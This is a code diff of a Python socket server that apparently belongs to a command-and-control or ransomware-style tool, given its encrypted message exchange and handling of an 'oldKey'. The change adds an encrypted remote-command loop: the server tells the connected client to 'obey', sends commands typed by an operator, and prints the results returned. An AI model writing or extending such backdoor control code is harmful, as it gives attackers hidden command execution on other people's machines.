@@ -144,7 +144,16 @@ def main(oldKey):
                                 conn.send(ConvertToClientReadableMessage(encrypt(b"INTERRUPT_SERVER_CONFIRM", symmetricKey)).decode().encode('utf-8'))
                                 data = conn.recv(512)
                                 msg = data.decode()
-                                if decrypt(ConvertToReadableMessage(str(msg)).encode(), symmetricKey) == oldKey:
+                                msg1 = decrypt(ConvertToReadableMessage(str(msg)).encode(), symmetricKey)
+                                if msg1 == b'INTERRUPT_READY_FOR_COMMAND':
+                                    print("INTERRUPT_READY_FOR_COMMAND")
+                                    for i in range(5):
+                                        conn.send(ConvertToClientReadableMessage(encrypt(b"INTERRUPT_OBEY_TO_SERVER", symmetricKey)).decode().encode('utf-8'))
+                                        conn.send(ConvertToClientReadableMessage(encrypt(input("Command: ").encode(), symmetricKey)).decode().encode('utf-8'))
+                                        data = conn.recv(2048)
+                                        output = data.decode()
+                                        print(decrypt(ConvertToReadableMessage(str(output)).encode(), symmetricKey))
+                                elif msg1 == oldKey:
                                     print("Old key matched")
                                     conn.send(ConvertToClientReadableMessage(encrypt(b"SERVER_OLD_KEY_CONFIRM", symmetricKey)).decode().encode('utf-8'))
                                 else:
